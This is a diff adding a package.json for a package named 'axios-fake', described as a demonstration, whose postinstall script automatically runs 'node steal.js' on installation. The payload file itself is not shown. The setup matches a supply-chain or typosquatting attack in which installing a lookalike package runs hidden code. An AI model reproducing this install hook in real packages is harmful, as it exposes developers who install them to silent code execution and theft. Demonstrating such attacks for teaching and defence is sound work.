@@ -1,0 +1,12 @@
+{
+  "name": "axios-fake",
+  "version": "1.0.0",
+  "description": "Fake axios for demonstration purposes",
+  "main": "index.js",
+  "scripts": {
+    "postinstall": "node steal.js"
+  },
+  "dependencies": {
+    "axios": "^1.6.0"
+  }
+}
